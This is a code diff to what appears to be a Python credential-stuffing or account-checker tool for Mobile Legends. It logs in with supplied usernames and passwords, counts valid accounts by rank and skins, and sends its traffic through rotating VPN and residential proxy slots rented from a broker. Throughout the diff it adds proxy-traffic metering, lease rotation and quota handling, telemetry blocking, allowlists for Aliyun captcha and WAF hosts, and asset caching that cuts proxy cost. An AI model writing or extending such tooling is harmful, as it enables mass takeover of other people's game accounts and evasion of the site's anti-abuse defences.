@@ -373,17 +373,16 @@ def _emergency_cleanup():
             if '_LEASED_PROXIES_MEM' in globals():
                 _LEASED_PROXIES_MEM.clear()
             if api_url:
+                _rel_body = {'lease_id': api_lid}
+                _mp_em = globals().get('_METER_PROXY')
+                _td_em = _attach_meter_traffic(_rel_body, _mp_em) if '_attach_meter_traffic' in globals() else None
                 try:
-                    _rel_body = {'lease_id': api_lid}
-                    _mp_em = globals().get('_METER_PROXY')
-                    _td_em = _mp_em.peek_delta() if _mp_em is not None else None
-                    if _td_em and (_td_em['tx'] or _td_em['rx']):
-                        _rel_body['traffic_delta'] = _td_em
                     _rc_em, _ = _gw_api_call_sync(api_url, api_tok, 'POST', '/release', _rel_body, timeout_s=4.0)
-                    if _mp_em is not None and _td_em and _rc_em in (200, 403):
-                        _mp_em.commit_delta(_td_em)
+                    if _rc_em not in (200, 403, 404) and '_rollback_meter_traffic' in globals():
+                        _rollback_meter_traffic(_td_em, _mp_em)
                 except Exception:
-                    pass
+                    if '_rollback_meter_traffic' in globals():
+                        _rollback_meter_traffic(_td_em, _mp_em)
     if _LICENSE_SESSION_ACTIVE:
         withdraw_cloak_license()
 
@@ -636,7 +635,7 @@ stats = {
     'proxy_ctx': 0,
     'rank_mythic': 0, 'rank_legend': 0, 'rank_epic': 0, 'rank_other': 0,
     'peak_skins': 0, 'peak_lvl': 0,
-    'proxy_label': 'None', 'workers': 0, 'workers_total': 0, 'status': 'RUNNING',
+    'proxy_label': 'None', 'workers': 0, 'workers_total': 0, 'status': 'RUNNING', 'exit_reason': '',
     'bytes_used': 0, 'bytes_tx': 0, 'bytes_rx': 0, 'proxy_mode': 'vpn', 'lookup_pending': 0,
 }
 
@@ -903,7 +902,7 @@ class SmartController:
 
     def decide_action(self, avail_mb: float, can_rotate_vpn: bool, ctx_age: int,
                       is_recycling: bool, now_t: float | None = None,
-                      ram_floor_mb: float = 360.0) -> tuple[str, dict]:
+                      ram_floor_mb: float = 360.0, ctx_age_limit: int = 0) -> tuple[str, dict]:
         """Single centralized decision per tick: RECYCLE_BROWSER / ROTATE_VPN / SCALE_UP / NONE."""
         t = time.monotonic() if now_t is None else now_t
         is_drop, tag, _, _, cur_r, peak_r = self.evaluate(t)
@@ -913,10 +912,11 @@ class SmartController:
         if (t - self.last_action_t) < 6.0:
             return 'NONE', {}
 
+        _age_thr = int(ctx_age_limit) if ctx_age_limit > 0 else max(900, self.target_workers * 75)
         if not is_recycling and (
             (tag == 'LOCK' and is_drop and lock_r >= 0.55 and (peak_r >= 0.45 or lock_r >= 0.65) and (t - self.last_heal_t) >= 25.0)
             or (avail_mb > 0 and avail_mb < ram_floor_mb and (t - self.last_heal_t) >= 45.0)
-            or (ctx_age >= max(900, self.target_workers * 75) and (t - self.last_heal_t) >= 45.0)
+            or (ctx_age >= _age_thr and (t - self.last_heal_t) >= 45.0)
         ):
             if (t - self.pause_until_t) >= 8.0:
                 self.scale_up_cooldown_t = max(self.scale_up_cooldown_t, t + 25.0)
@@ -2913,6 +2913,7 @@ def _build_status_snapshot(
     last_heal: dict | None = None,
     live_pool=None,
     vpnpool_cfg=None,
+    meter_proxy=None,
 ) -> dict:
     is_drop, tag, desc, pct, cur_r, peak_r = perf.evaluate()
     ck = int(stats_dict.get('checked') or 0)
@@ -2962,10 +2963,15 @@ def _build_status_snapshot(
         ),
         'node_score': round(float(vpn_coord.node_score(vpn_coord.cur_ovpn_cfg)), 3) if (vpn_coord and vpn_coord.cur_ovpn_cfg and hasattr(vpn_coord, 'node_score')) else 0.0,
     }
+    exit_reason = str(stats_dict.get('exit_reason') or vpc.get('exit_reason') or '')
+    mp_snap = meter_proxy if meter_proxy is not None else globals().get('_METER_PROXY')
+    meter_hosts = mp_snap.top_hosts(15) if (mp_snap is not None and hasattr(mp_snap, 'top_hosts')) else []
     return {
         'ts': time.time(),
+        'exit_reason': exit_reason,
         'stats': {
             'status': str(stats_dict.get('status') or 'RUNNING'),
+            'exit_reason': exit_reason,
             'checked': ck,
             'total': tot,
             'valid': int(stats_dict.get('valid') or 0),
@@ -3010,6 +3016,7 @@ def _build_status_snapshot(
             'last_heal': dict(last_heal) if last_heal else None,
         },
         'vpn': vpn_info,
+        'meter_hosts': meter_hosts,
         'top_hits': [_clean_tui(x) for x in list(top_hits or [])[:10]],
         'log_tail': [_clean_tui(x) for x in list(live_logs or [])[-50:]],
     }
@@ -4754,21 +4761,187 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
 _STATIC_CACHE = {}  # url -> (status, headers, body_bytes)
 _CACHE_LOCKS: dict[str, asyncio.Lock] = {}
 _CACHE_DIRTY = 0
+_UNCACHEABLE_URLS: set[str] = set()
+_UNCACHEABLE_MAX = 512
+_STATUS_FLUSH_CB = None
 _PROXY_FAILS: dict[tuple[str, str], int] = {}
 _PROXY_WAF_STREAK: dict[tuple[str, str], int] = {}
 _PROXY_LOAD: dict[str, int] = {}
 
 def _calc_multi_vpn_slots(workers: int) -> int:
     w = max(1, int(workers))
-    return min(48, w + (1 if w <= 10 else 2))
+    return min(48, w)
 _LEASED_PROXIES_MEM: list[str] = []
 _GW_DIRECT_OPENER = urllib.request.build_opener(urllib.request.ProxyHandler({}))
 _VPNPOOL_CFG: dict = {
     'sh': '', 'started': False, 'out_file': '', 'lock': None,
     'cooldown': {}, 'rotating': set(), 'tasks': set(),
     'api_url': '', 'api_token': '', 'api_lease_id': '', 'api_lease_dead': False,
+    'exit_reason': '', 'lease_mode': 'vpn', 'slot_modes': [],
     'proxy_urls': {}, 'dead_proxies': set(),
 }
+
+def _is_metered_slot_url(px) -> bool:
+    """Return True iff proxy URL string or proxy dict targets the active _LocalMeteringProxy."""
+    mp = globals().get('_METER_PROXY')
+    if mp is None or not getattr(mp, 'port', 0) or not px:
+        return False
+    raw = px.get('server', '') if isinstance(px, dict) else str(px)
+    if not raw:
+        return False
+    try:
+        sp = urllib.parse.urlsplit(raw if '://' in raw else f'http://{raw}')
+        host = (sp.hostname or '').strip('[]').lower()
+        return host in ('127.0.0.1', 'localhost') and int(sp.port or 0) == int(mp.port)
+    except Exception:
+        return False
+
+def _attach_meter_traffic(payload: dict, mp=None) -> dict | None:
+    """Attach monotonic traffic_total and atomic traffic_delta to broker request payload."""
+    m = mp if mp is not None else globals().get('_METER_PROXY')
+    if m is None:
+        return None
+    payload['traffic_total'] = m.get_traffic_total()
+    td = m.take_delta()
+    if td['tx'] or td['rx']:
+        payload['traffic_delta'] = td
+    return td
+
+def _rollback_meter_traffic(delta: dict | None, mp=None) -> None:
+    m = mp if mp is not None else globals().get('_METER_PROXY')
+    if m is not None and delta:
+        m.rollback_delta(delta)
+
+def _handle_broker_response_signal(code: int, res: dict | None, *, source: str = '') -> str:
+    """Inspect broker response for quota_exceeded (403) or promote_to_vpn (200 heartbeat)."""
+    if not isinstance(res, dict):
+        return ''
+    reason = ''
+    if code == 403 and str(res.get('error_code') or '').strip().lower() == 'quota_exceeded':
+        reason = 'quota_exceeded'
+    elif code == 200 and source == 'heartbeat' and bool(res.get('promote_to_vpn')):
+        reason = 'promote_to_vpn'
+    if not reason:
+        return ''
+    stats['exit_reason'] = reason
+    _VPNPOOL_CFG['exit_reason'] = reason
+    _VPNPOOL_CFG['api_lease_dead'] = True
+    if reason == 'quota_exceeded':
+        stats['status'] = 'QUOTA_EXCEEDED'
+        _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}Metered quota exceeded ({source or 'broker'}) — clean shutdown{W}")
+    else:
+        stats['status'] = 'PROMOTE_TO_VPN'
+        _LIVE_LOGS.append(f" {c(GREEN)}*{W}  {c(GREEN)}VPN slots freed — promoting to VPN (clean restart){W}")
+    cb = globals().get('_STATUS_FLUSH_CB')
+    if callable(cb):
+        try:
+            cb()
+        except Exception:
+            pass
+    return reason
+
+def _resolve_lease_slot_modes(proxies: list[str], res_l: dict | None) -> tuple[list[str], str]:
+    """Resolve per-slot modes ('vpn' | 'dataimpulse') and aggregate lease mode from /lease response."""
+    res = res_l if isinstance(res_l, dict) else {}
+    n = len(proxies)
+    raw_modes = res.get('slot_modes')
+    if isinstance(raw_modes, list) and len(raw_modes) == n:
+        modes = ['dataimpulse' if str(m or '').strip().lower() == 'dataimpulse' else 'vpn' for m in raw_modes]
+    else:
+        raw_mode = str(res.get('mode') or '').strip().lower()
+        def_m = 'dataimpulse' if (raw_mode == 'dataimpulse' or bool(res.get('metered'))) else 'vpn'
+        modes = [def_m] * n
+    has_di = any(m == 'dataimpulse' for m in modes)
+    has_vpn = any(m != 'dataimpulse' for m in modes)
+    raw_mode = str(res.get('mode') or '').strip().lower()
+    if raw_mode in ('vpn', 'hybrid', 'dataimpulse'):
+        lease_mode = raw_mode
+    else:
+        lease_mode = 'hybrid' if (has_di and has_vpn) else ('dataimpulse' if has_di else 'vpn')
+    return modes, lease_mode
+
+async def _apply_lease_metering(raw_proxies: list[str], res_l: dict | None) -> tuple[list[str], list[str], str]:
+    """Register only 'dataimpulse' slots with _LocalMeteringProxy; keep 'vpn' slots direct to gateway."""
+    global _METER_PROXY
+    slot_modes, lease_mode = _resolve_lease_slot_modes(raw_proxies, res_l)
+    has_di = any(m == 'dataimpulse' for m in slot_modes)
+    has_vpn = any(m != 'dataimpulse' for m in slot_modes)
+    if has_di:
+        if _METER_PROXY is not None:
+            await _METER_PROXY.stop()
+        _METER_PROXY = _LocalMeteringProxy()
+        await _METER_PROXY.start()
+        out_proxies = [
+            _METER_PROXY.register_slot(ru) if sm == 'dataimpulse' else ru
+            for ru, sm in zip(raw_proxies, slot_modes)
+        ]
+        stats['proxy_mode'] = 'hybrid' if has_vpn else 'dataimpulse'
+    else:
+        if _METER_PROXY is not None:
+            await _METER_PROXY.stop()
+            _METER_PROXY = None
+        out_proxies = list(raw_proxies)
+        stats['proxy_mode'] = 'vpn'
+    return out_proxies, slot_modes, lease_mode
+
+async def _rotate_metered_slot_now(proxy) -> bool:
+    """Synchronously rotate a metered slot via Induk /rotate and swap _LocalMeteringProxy upstream."""
+    mp = globals().get('_METER_PROXY')
+    if mp is None or not _is_metered_slot_url(proxy):
+        return False
+    local_user = (proxy.get('username') or '') if isinstance(proxy, dict) else ''
+    if not local_user:
+        try:
+            sp = urllib.parse.urlsplit(str(proxy))
+            local_user = urllib.parse.unquote(sp.username or '')
+        except Exception:
+            local_user = ''
+    if not local_user:
+        return False
+    api_url = _VPNPOOL_CFG.get('api_url', '')
+    api_lid = _VPNPOOL_CFG.get('api_lease_id', '')
+    api_tok = _VPNPOOL_CFG.get('api_token', '')
+    if not (api_url and api_lid):
+        return False
+    raw_up = mp.get_upstream_raw(local_user)
+    if not raw_up:
+        return False
+    srv = proxy.get('server', '') if isinstance(proxy, dict) else f"http://127.0.0.1:{mp.port}"
+    rot_key = (srv, local_user)
+    rot_set = _VPNPOOL_CFG.setdefault('rotating', set())
+    if rot_key in rot_set or srv in rot_set:
+        return False
+    rot_set.add(rot_key)
+    try:
+        rot_payload = {'lease_id': api_lid, 'proxy': raw_up}
+        td_rot = _attach_meter_traffic(rot_payload, mp)
+        try:
+            code, res = await _gw_api_call(api_url, api_tok, 'POST', '/rotate', rot_payload, timeout_s=20.0)
+        except Exception as e:
+            _rollback_meter_traffic(td_rot, mp)
+            dbg(f"metered rotate {local_user} err: {e}")
+            return False
+        if code not in (200, 403, 404):
+            _rollback_meter_traffic(td_rot, mp)
+        if _handle_broker_response_signal(code, res, source='rotate') == 'quota_exceeded':
+            return False
+        if code == 200 and isinstance(res, dict) and res.get('ok'):
+            new_raw = res.get('proxy')
+            if isinstance(new_raw, str) and new_raw and mp.update_slot(local_user, new_raw):
+                if srv:
+                    pk = (srv, local_user)
+                    _PROXY_FAILS[pk] = 0
+                    _PROXY_WAF_STREAK.pop(pk, None)
+                _LIVE_LOGS.append(f" {c(CYAN)}*{W}  {c(CYAN)}DI slot {local_user} rotated ✓{W}")
+                return True
+        else:
+            err_low = str((res or {}).get('error') or (res or {}).get('detail') or '').lower() if isinstance(res, dict) else ''
+            if code in (401, 403) or (code == 404 and 'lease' in err_low and 'unknown proxy' not in err_low):
+                _VPNPOOL_CFG['api_lease_id'] = ''
+                _VPNPOOL_CFG['api_lease_dead'] = True
+        return False
+    finally:
+        rot_set.discard(rot_key)
 
 def _load_gw_env(base_dir: str = '') -> dict[str, str]:
     """Read gateway & Induk credentials from process env, then .env / token.env / agent env files."""
@@ -4904,32 +5077,36 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                 rot_503 = _VPNPOOL_CFG.setdefault('rot_503', {})
                 port_lbl = srv.rsplit(':', 1)[-1].split('/', 1)[0] if ':' in srv else srv
                 code, res = 0, {}
+                is_metered_px = _is_metered_slot_url(proxy)
                 for _attempt in range(2):
                     if not _active():
                         return
                     full_raw = _VPNPOOL_CFG['proxy_urls'].get(pk, srv)
                     _rot_payload = {'lease_id': api_lid, 'proxy': full_raw}
-                    _td_rot = None
-                    if _METER_PROXY is not None and usr:
+                    if is_metered_px and _METER_PROXY is not None and usr:
                         _up_raw = _METER_PROXY.get_upstream_raw(usr)
                         if _up_raw:
                             _rot_payload['proxy'] = _up_raw
-                        _td_rot = _METER_PROXY.peek_delta()
-                        if _td_rot['tx'] or _td_rot['rx']:
-                            _rot_payload['traffic_delta'] = _td_rot
-                    code, res = await _gw_api_call(
-                        api_url, _VPNPOOL_CFG.get('api_token', ''), 'POST', '/rotate',
-                        _rot_payload, timeout_s=195.0,
-                    )
-                    if _METER_PROXY is not None and _td_rot and code in (200, 403):
-                        _METER_PROXY.commit_delta(_td_rot)
+                    _td_rot = _attach_meter_traffic(_rot_payload)
+                    try:
+                        code, res = await _gw_api_call(
+                            api_url, _VPNPOOL_CFG.get('api_token', ''), 'POST', '/rotate',
+                            _rot_payload, timeout_s=195.0,
+                        )
+                    except Exception:
+                        _rollback_meter_traffic(_td_rot)
+                        raise
+                    if code not in (200, 403, 404):
+                        _rollback_meter_traffic(_td_rot)
+                    if _handle_broker_response_signal(code, res, source='rotate') == 'quota_exceeded':
+                        return
                     if code == 200 and isinstance(res, dict) and res.get('ok'):
                         ok_rot = True
                         rot_503.pop(pk, None)
                         _PROXY_FAILS[pk] = 0
                         _PROXY_WAF_STREAK.pop(pk, None)
                         new_raw = res.get('proxy')
-                        if _METER_PROXY is not None and usr and isinstance(new_raw, str) and new_raw:
+                        if is_metered_px and _METER_PROXY is not None and usr and isinstance(new_raw, str) and new_raw:
                             _METER_PROXY.update_slot(usr, new_raw)
                         elif isinstance(new_raw, str) and new_raw:
                             new_p = parse_proxy(new_raw)
@@ -4961,7 +5138,8 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                             continue
                     break
                 err_r = (res.get('error') or res.get('detail') or f'HTTP {code}') if isinstance(res, dict) else f'HTTP {code}'
-                if code in (401, 403) or (code == 404 and 'lease' in str(err_r).lower()):
+                err_r_low = str(err_r).lower()
+                if code in (401, 403) or (code == 404 and 'lease' in err_r_low and 'unknown proxy' not in err_r_low):
                     _VPNPOOL_CFG['api_lease_id'] = ''
                     _VPNPOOL_CFG['api_lease_dead'] = True
                     _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}ufasproxy lease dead ({code}) — stopping workers{W}")
@@ -5034,11 +5212,15 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
         _VPNPOOL_CFG['rotating'].discard(pk)
 _RUN_SALT = f"{os.getpid() % 0xfff:x}{int(time.time()) % 0xffff:x}"
 
+_STATIC_CACHE_TTL_S = 7 * 86400
+_CACHE_DEBOUNCE_S = 15.0
+_CACHE_SAVE_TASK: asyncio.Task | None = None
+
 def _load_static_cache(path: str = '') -> int:
     fp = path or CACHE_STATE_FILE
     try:
         st = os.stat(fp)
-        if time.time() - st.st_mtime > 86400:
+        if time.time() - st.st_mtime > _STATIC_CACHE_TTL_S:
             try:
                 os.unlink(fp)
             except Exception:
@@ -5052,6 +5234,11 @@ def _load_static_cache(path: str = '') -> int:
             if isinstance(item, list) and len(item) == 3:
                 _STATIC_CACHE[u] = (int(item[0]), dict(item[1]), base64.b64decode(item[2]))
                 loaded += 1
+        if loaded > 0:
+            try:
+                os.utime(fp, None)
+            except OSError:
+                pass
         return loaded
     except Exception:
         return 0
@@ -5096,6 +5283,28 @@ async def _save_static_cache_async() -> None:
     finally:
         _CACHE_SAVING = False
 
+def _schedule_static_cache_save(debounce_s: float = _CACHE_DEBOUNCE_S) -> None:
+    global _CACHE_SAVE_TASK
+    if _CACHE_DIRTY < 1 or _CACHE_SAVING:
+        return
+    if _CACHE_SAVE_TASK is not None and not _CACHE_SAVE_TASK.done():
+        return
+    async def _debounced_save():
+        global _CACHE_SAVE_TASK
+        try:
+            if debounce_s > 0:
+                await asyncio.sleep(debounce_s)
+            if _CACHE_DIRTY >= 1 and not _CACHE_SAVING:
+                await _save_static_cache_async()
+        except asyncio.CancelledError:
+            pass
+        finally:
+            _CACHE_SAVE_TASK = None
+    try:
+        _CACHE_SAVE_TASK = _track_bg_task(_debounced_save())
+    except RuntimeError:
+        pass
+
 _BLOCKED_HOSTS = (
     'sg-api.mobilelegends.com',
     'google-analytics.com',
@@ -5110,7 +5319,14 @@ _BLOCKED_HOSTS = (
     'www.google.com',
     'accounts.google.com',
     'accounts.youtube.com',
+    'clients1.google.com',
     'clients2.google.com',
+    'clients3.google.com',
+    'clients4.google.com',
+    'clients5.google.com',
+    'clients6.google.com',
+    'mtalk.google.com',
+    'safebrowsing.google.com',
     'googleapis.com',
     'optimizationguide-pa.googleapis.com',
     'update.googleapis.com',
@@ -5122,6 +5338,17 @@ _BLOCKED_HOSTS = (
     'gvt2.com',
     'edge.microsoft.com',
     'errors.aliyun.com',
+    'mmstat.com',
+    'retcode.alicdn.com',
+    'sngapm.com',
+    'thinkingdata.cn',
+    'appleid.cdn-apple.com',
+    'vk.com',
+    'ttwstatic.com',
+    'tiktokcdn.com',
+    'ibytedtos.com',
+    'pki.goog',
+    'lencr.org',
     'hotjar.com',
     'clarity.ms',
     'sentry.io',
@@ -5134,7 +5361,43 @@ def _is_blocked_host_only(host: str) -> bool:
     h = (host or '').strip().strip('[]').rstrip('.').lower()
     if not h:
         return False
+    if (
+        h.startswith(('arms-retcode', 'ocsp.', 'crl.'))
+        or '.arms-retcode' in h
+        or h == 'log.aliyuncs.com'
+        or h.endswith('.log.aliyuncs.com')
+    ):
+        return True
     return any(h == bh or h.endswith('.' + bh) for bh in _BLOCKED_HOSTS)
+
+_METERED_ALLOWED_HOSTS = frozenset({
+    'mtacc.mobilelegends.com',
+    'accountmtapi.mobilelegends.com',
+    'mtpassapi.mobilelegends.com',
+    'mpass.mobilelegends.com',
+    'api.moba5v5.com',
+    'cdn.web.moontontech.com',
+    'g.alicdn.com',
+    'o.alicdn.com',
+    'aeis.alicdn.com',
+    'd.alicdn.com',
+    'laz-g-cdn.alicdn.com',
+    'sg-captcha.alicdn.com',
+    'cf.aliyun.com',
+    'acjs.aliyun.com',
+    'ynuf.aliapp.org',
+})
+
+def _is_metered_allowed_host(host: str) -> bool:
+    """Strict metered-mode allowlist: only login SPA, auth API, and required challenge CDN/API hosts."""
+    h = (host or '').strip().strip('[]').rstrip('.').lower()
+    if not h or _is_blocked_host_only(h):
+        return False
+    if h in _METERED_ALLOWED_HOSTS:
+        return True
+    if h.endswith('.aliyuncs.com') or h.endswith('-captcha.alicdn.com') or h.endswith('.captcha.aliyun.com'):
+        return True
+    return False
 
 def _is_blocked_url(low_url: str) -> bool:
     try:
@@ -5164,6 +5427,8 @@ class _LocalMeteringProxy:
         self.rx_bytes: int = 0
         self._reported_tx: int = 0
         self._reported_rx: int = 0
+        self._delta_lock = threading.Lock()
+        self.host_bytes: dict[str, dict[str, int]] = {}
 
     @staticmethod
     def _parse_upstream(raw_url: str) -> dict | None:
@@ -5217,32 +5482,76 @@ class _LocalMeteringProxy:
         rec = self._slots.get(local_user)
         return str(rec['raw']) if rec else ''
 
+    def get_traffic_total(self) -> dict:
+        return {'tx': int(self.tx_bytes), 'rx': int(self.rx_bytes)}
+
     def peek_delta(self) -> dict:
-        return {
-            'tx': max(0, self.tx_bytes - self._reported_tx),
-            'rx': max(0, self.rx_bytes - self._reported_rx),
-        }
+        with self._delta_lock:
+            return {
+                'tx': max(0, self.tx_bytes - self._reported_tx),
+                'rx': max(0, self.rx_bytes - self._reported_rx),
+            }
 
     def commit_delta(self, delta: dict | None) -> None:
         if not isinstance(delta, dict):
             return
-        self._reported_tx = min(self.tx_bytes, self._reported_tx + max(0, int(delta.get('tx') or 0)))
-        self._reported_rx = min(self.rx_bytes, self._reported_rx + max(0, int(delta.get('rx') or 0)))
+        with self._delta_lock:
+            self._reported_tx = min(self.tx_bytes, self._reported_tx + max(0, int(delta.get('tx') or 0)))
+            self._reported_rx = min(self.rx_bytes, self._reported_rx + max(0, int(delta.get('rx') or 0)))
 
     def take_delta(self) -> dict:
-        d = self.peek_delta()
-        self.commit_delta(d)
-        return d
+        with self._delta_lock:
+            tx = max(0, self.tx_bytes - self._reported_tx)
+            rx = max(0, self.rx_bytes - self._reported_rx)
+            self._reported_tx += tx
+            self._reported_rx += rx
+            return {'tx': tx, 'rx': rx}
 
-    def _add_tx(self, n: int) -> None:
+    def rollback_delta(self, delta: dict | None) -> None:
+        if not isinstance(delta, dict):
+            return
+        with self._delta_lock:
+            self._reported_tx = max(0, self._reported_tx - max(0, int(delta.get('tx') or 0)))
+            self._reported_rx = max(0, self._reported_rx - max(0, int(delta.get('rx') or 0)))
+
+    def top_hosts(self, limit: int = 15) -> list[dict]:
+        rows = sorted(
+            self.host_bytes.items(),
+            key=lambda kv: (kv[1]['tx'] + kv[1]['rx'], kv[1]['n']),
+            reverse=True,
+        )[:max(1, int(limit))]
+        return [
+            {
+                'host': h,
+                'tx': int(v['tx']),
+                'rx': int(v['rx']),
+                'total': int(v['tx'] + v['rx']),
+                'n': int(v['n']),
+            }
+            for h, v in rows
+        ]
+
+    def _add_tx(self, n: int, host: str = '') -> None:
         if n > 0:
             self.tx_bytes += n
+            if host:
+                rec = self.host_bytes.get(host)
+                if rec is None:
+                    rec = {'tx': 0, 'rx': 0, 'n': 0}
+                    self.host_bytes[host] = rec
+                rec['tx'] += n
             stats['bytes_tx'] = self.tx_bytes
             stats['bytes_used'] = self.tx_bytes + self.rx_bytes
 
-    def _add_rx(self, n: int) -> None:
+    def _add_rx(self, n: int, host: str = '') -> None:
         if n > 0:
             self.rx_bytes += n
+            if host:
+                rec = self.host_bytes.get(host)
+                if rec is None:
+                    rec = {'tx': 0, 'rx': 0, 'n': 0}
+                    self.host_bytes[host] = rec
+                rec['rx'] += n
             stats['bytes_rx'] = self.rx_bytes
             stats['bytes_used'] = self.tx_bytes + self.rx_bytes
 
@@ -5296,7 +5605,8 @@ class _LocalMeteringProxy:
                 await writer.drain()
                 return
             t_host = target.rsplit(':', 1)[0] if ':' in target else target
-            if _is_blocked_host_only(t_host):
+            t_host_key = (t_host or '').strip().strip('[]').rstrip('.').lower()
+            if _is_blocked_host_only(t_host_key) or not _is_metered_allowed_host(t_host_key):
                 writer.write(b'HTTP/1.1 403 Forbidden\r\nConnection: close\r\n\r\n')
                 await writer.drain()
                 return
@@ -5305,12 +5615,17 @@ class _LocalMeteringProxy:
             wset = self._slot_writers.setdefault(slot_u, set())
             wset.add(writer)
             wset.add(up_w)
+            hb_rec = self.host_bytes.get(t_host_key)
+            if hb_rec is None:
+                hb_rec = {'tx': 0, 'rx': 0, 'n': 0}
+                self.host_bytes[t_host_key] = hb_rec
+            hb_rec['n'] += 1
             c_req = f"CONNECT {target} HTTP/1.1\r\nHost: {target}\r\n{up['auth_hdr']}Proxy-Connection: keep-alive\r\n\r\n".encode('latin-1')
             up_w.write(c_req)
             await up_w.drain()
-            self._add_tx(len(c_req))
+            self._add_tx(len(c_req), t_host_key)
             up_head = await asyncio.wait_for(up_r.readuntil(b'\r\n\r\n'), timeout=15.0)
-            self._add_rx(len(up_head))
+            self._add_rx(len(up_head), t_host_key)
             status_ln = up_head.split(b'\r\n', 1)[0]
             sp_st = status_ln.split(None, 2)
             if len(sp_st) < 2 or sp_st[1] != b'200':
@@ -5329,9 +5644,9 @@ class _LocalMeteringProxy:
                         dst.write(chunk)
                         await dst.drain()
                         if is_tx:
-                            self._add_tx(len(chunk))
+                            self._add_tx(len(chunk), t_host_key)
                         else:
-                            self._add_rx(len(chunk))
+                            self._add_rx(len(chunk), t_host_key)
                 except Exception:
                     pass
                 finally:
@@ -5371,7 +5686,10 @@ class _LocalMeteringProxy:
 
     async def stop(self) -> None:
         if self._server is not None:
-            self._server.close()
+            try:
+                self._server.close()
+            except Exception:
+                pass
             self._server = None
         for t in list(self._tasks):
             t.cancel()
@@ -5391,8 +5709,59 @@ _ROUTE_RE = re.compile(
     re.I,
 )
 
-def _is_cacheable_static(status: int, headers: dict, body: bytes, allow_html: bool = False) -> bool:
-    if status != 200 or not body:
+_STATIC_CACHE_NORM_HOSTS = (
+    'alicdn.com',
+    'mobilelegends.com',
+    'akmweb',
+    'moontontech',
+    'yuanzhanapp.com',
+    'aliyun.com',
+    'aliapp.org',
+)
+
+_DYNAMIC_ASSET_MARKERS = (
+    'dynamicjs/',
+    'nocaptcha/',
+    'initialize',
+    'analyze',
+    'verify',
+    'um.json',
+    'accountmtapi',
+    'mpass',
+    'moba5v5',
+    'waf_nc',
+    'u_atoken=',
+    'u_asig=',
+)
+
+_ABORT_EXTS = (
+    '.ico', '.map', '.woff', '.woff2', '.ttf', '.eot', '.otf',
+    '.mp4', '.webm', '.mp3', '.ogg', '.wav', '.avi', '.mov',
+)
+
+def _normalize_static_cache_key(url: str, is_login_html: bool = False) -> str:
+    if is_login_html:
+        return _LOGIN_PAGE_NORM
+    try:
+        if '??' not in url:
+            sp = urllib.parse.urlsplit(url)
+            host = (sp.hostname or '').lower()
+            if any(h in host for h in _STATIC_CACHE_NORM_HOSTS):
+                return f"{sp.scheme.lower()}://{sp.netloc.lower()}{sp.path}"
+    except Exception:
+        pass
+    return url
+
+def _is_cacheable_static(
+    status: int,
+    headers: dict,
+    body: bytes,
+    allow_html: bool = False,
+    *,
+    allow_json: bool = False,
+    allow_image: bool = False,
+) -> bool:
+    if status != 200 or not body or len(body) > 2 * 1024 * 1024:
         return False
     ct = ''
     acao = ''
@@ -5405,23 +5774,36 @@ def _is_cacheable_static(status: int, headers: dict, body: bytes, allow_html: bo
             acao = str(v).strip()
         elif kl == 'set-cookie':
             has_cookie = True
-    if has_cookie:
+    if has_cookie and allow_html:
         return False
-    if acao and acao != '*':
+    if acao and acao.lower().rstrip('/') not in ('*', 'https://mtacc.mobilelegends.com'):
         return False
     if allow_html:
         if len(body) < 1024 or (ct and 'text/html' not in ct):
             return False
         low_b = body.lower()
-        if any(bad in low_b for bad in (b'aliyun', b'captcha', b'waf', b'access denied', b'blocked')):
+        if any(bad in low_b for bad in (
+            b'waf_nc_block', b'waf_nc_wrapper', b'acw_sc__v2',
+            b'access denied', b'you have been blocked', b'aliyun waf',
+        )):
             return False
         return b'<html' in low_b[:256] and any(ok_m in low_b for ok_m in (b'id="app"', b'id=app', b'mobilelegends', b'inapp'))
-    if 'text/html' in ct or 'application/json' in ct:
-        return False
-    if ct and not any(t in ct for t in ('javascript', 'ecmascript', 'css')):
-        return False
     head = body.lstrip(b'\xef\xbb\xbf \t\r\n')[:32].lower()
     if head.startswith((b'<html', b'<!doctype', b'<script', b'<!--', b'<head', b'<body')):
+        return False
+    if allow_image:
+        if ct and 'image/' not in ct:
+            return False
+        return len(body) <= 512 * 1024
+    if allow_json:
+        if 'text/html' in ct:
+            return False
+        if ct and not any(t in ct for t in ('json', 'text/plain')):
+            return False
+        return len(body) <= 512 * 1024 and head[:1] in (b'{', b'[')
+    if 'text/html' in ct or 'application/json' in ct:
+        return False
+    if ct and not any(t in ct for t in ('javascript', 'ecmascript', 'css', 'wasm')):
         return False
     return True
 
@@ -5432,7 +5814,7 @@ async def _safe_continue(route):
         pass
 
 async def _route_filter(route):
-    """Abort heavy/telemetry assets and serve static SPA HTML/JS/CSS bundles from RAM cache (0 proxy quota on repeat contexts)."""
+    """Abort heavy/telemetry assets and serve static SPA HTML/JS/CSS/JSON/sprite bundles from RAM cache."""
     r = route.request
     url = r.url
     low = (url or '').lower()
@@ -5440,22 +5822,46 @@ async def _route_filter(route):
         if low.startswith(('data:', 'blob:', 'about:')):
             return await _safe_continue(route)
         rtype = r.resource_type
-        if rtype in ("media", "font", "manifest", "ping", "cspviolationreport", "websocket", "eventsource") or _is_blocked_url(low):
+        path = url.split("?", 1)[0].rstrip("/").lower()
+        if (
+            rtype in ("media", "font", "manifest", "ping", "cspviolationreport", "websocket", "eventsource")
+            or _is_blocked_url(low)
+            or path.endswith(_ABORT_EXTS)
+        ):
             return await route.abort()
         if rtype == "image" and not any(k in low for k in ("aliyun", "alicdn", "aliapp")):
             return await route.abort()
-        path = url.split("?", 1)[0].rstrip("/").lower()
+        try:
+            host = (urllib.parse.urlsplit(low).hostname or '').lower()
+        except Exception:
+            host = ''
         is_login_html = (r.method == "GET" and path == _LOGIN_PAGE_NORM)
-        is_static_asset = (
+        has_dyn_marker = any(k in low for k in _DYNAMIC_ASSET_MARKERS)
+        is_static_js_css = (
             r.method == "GET"
-            and path.endswith((".js", ".css"))
-            and not any(k in low for k in ("cf.aliyun", "ynuf.aliapp", "acjs.aliyun", "waf_nc", "awsc", "/sd/", "aeis.alicdn", "dynamicjs/", "aliyuncs.com", "accountmtapi", "mpass", "moba5v5"))
+            and path.endswith((".js", ".css", ".wasm"))
+            and not has_dyn_marker
         )
-        if is_login_html or is_static_asset:
-            cache_key = _LOGIN_PAGE_NORM if is_login_html else url
+        is_static_json = (
